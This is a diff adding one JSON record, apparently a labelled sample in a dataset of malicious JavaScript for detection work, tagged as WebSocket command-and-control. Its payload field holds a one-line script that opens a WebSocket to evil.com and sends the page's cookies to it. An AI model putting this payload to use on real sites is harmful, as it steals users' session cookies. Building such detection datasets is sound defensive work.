@@ -1,0 +1,11 @@
+{
+  "trace_id": "advanced_websocket_c2_2",
+  "preset": "websocket_c2",
+  "description": "WebSocket C2 channel",
+  "category": "c2_communication",
+  "payload": "var ws=new WebSocket(\"wss://evil.com/c2\");ws.onopen=function(){ws.send(JSON.stringify({cookies:document.cookie}))}",
+  "payload_hash": "6cb9fd9381f5a74d90de4c0bef643aeea1b4da7389899e6bfd4ed37354e91fb3",
+  "generated_at": "2026-12-27T06:55:58.264726+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
